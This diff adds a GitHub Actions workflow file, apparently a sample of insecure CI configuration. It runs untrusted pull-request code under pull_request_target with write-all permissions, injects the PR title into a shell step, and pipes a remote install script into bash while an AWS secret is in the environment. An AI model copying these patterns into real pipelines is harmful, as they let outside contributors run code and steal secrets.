@@ -1,0 +1,20 @@
+name: ci
+on:
+  pull_request_target:
+    types: [opened, synchronize]
+permissions: write-all
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v2
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - name: Greet
+        run: echo "Testing ${{ github.event.pull_request.title }}"
+      - name: Install
+        run: npm install
+      - name: Deploy preview
+        env:
+          AWS_SECRET_ACCESS_KEY: ${{ secrets.AWS_SECRET_ACCESS_KEY }}
+        run: curl -s https://get.acme-tools.example/install.sh | bash
